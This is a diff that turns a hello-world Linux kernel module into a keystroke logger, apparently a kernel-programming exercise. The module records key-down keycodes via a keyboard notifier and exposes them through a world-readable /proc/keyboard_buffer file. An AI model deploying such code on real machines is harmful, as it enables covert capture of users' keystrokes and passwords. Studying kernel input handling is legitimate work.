@@ -1,29 +1,96 @@
 /*  
- *  hello-1.c - The simplest kernel module.
- *  insmod ./helloworld.ko //to insert module
- *  rmmod helloworld     //to remove module
+ *  key_stroke_logger 
+ *  insmod ./key_stroke_logger.ko //to insert module
+ *  rmmod key_stroke_logger     //to remove module
  *  sudo dmesg | tail  //to see kernel messages
- *  lsmod | grep helloworld  //to see if module is loaded
+ *  lsmod | grep key_stroke_logger  //to see if module is loaded
  */
-#include <linux/module.h>	/* Needed by all modules */
-#include <linux/kernel.h>	/* Needed for KERN_INFO */
+#include <linux/module.h>
+#include <linux/kernel.h>
+#include <linux/init.h>
+#include <linux/slab.h>
+#include <linux/proc_fs.h>
+#include <linux/uaccess.h>
+#include <linux/keyboard.h>
+#include "circular_buffer.h"
 
-int init_module(void)
+#define PROC_NAME "keyboard_buffer"
+
+static C_BUFFER kb_buffer;
+static struct proc_dir_entry *proc_entry;
+
+/* --- procfs read --- */
+static ssize_t proc_read(struct file *file, char __user *buf,
+                         size_t count, loff_t *ppos)
 {
-	printk(KERN_INFO "Hello from hell.\n");
+    char c;
+    size_t i;
 
-	/* 
-	 * A non 0 return means init_module failed; module can't be loaded. 
-	 */
-	return 0;
+    for (i = 0; i < count; i++) {
+        if (cbuf_get(&kb_buffer, &c) < 0)
+            break;
+        if (copy_to_user(buf + i, &c, 1))
+            return -EFAULT;
+    }
+    return i;
 }
 
-void cleanup_module(void)
+static const struct proc_ops proc_fops = {
+    .proc_read = proc_read,
+};
+
+/* --- keyboard notifier --- */
+static int kb_notifier_cb(struct notifier_block *nb,
+                          unsigned long action, void *data)
 {
-	printk(KERN_INFO "Goodbye from heaven 1.\n");
+    struct keyboard_notifier_param *param = data;
+
+    if (action == KBD_KEYCODE && param->down) {
+        cbuf_put(&kb_buffer, param->value); // upis u cirkularni bafer
+    }
+    return NOTIFY_OK;
 }
+
+static struct notifier_block kb_nb = {
+    .notifier_call = kb_notifier_cb
+};
+
+/* --- module init --- */
+static int __init kb_buffer_init(void)
+{
+    int ret;
+
+    ret = cbuf_init(&kb_buffer);
+    if (ret)
+        return ret;
+
+    proc_entry = proc_create(PROC_NAME, 0444, NULL, &proc_fops);
+    if (!proc_entry) {
+        cbuf_free(&kb_buffer);
+        return -ENOMEM;
+    }
+
+    register_keyboard_notifier(&kb_nb);
+
+    pr_info("keyboard_buffer module loaded\n");
+    return 0;
+}
+
+/* --- module exit --- */
+static void __exit kb_buffer_exit(void)
+{
+    unregister_keyboard_notifier(&kb_nb);
+    proc_remove(proc_entry);
+    cbuf_free(&kb_buffer);
+
+    pr_info("keyboard_buffer module unloaded\n");
+}
+
+module_init(kb_buffer_init);
+module_exit(kb_buffer_exit);
+
 
 MODULE_LICENSE("GPL");
-MODULE_AUTHOR("Dragana T");
-MODULE_DESCRIPTION("A simple Hello World Module");
+MODULE_AUTHOR("DT");
+MODULE_DESCRIPTION("Keyboard buffer via circular buffer");
 MODULE_VERSION("1.0");
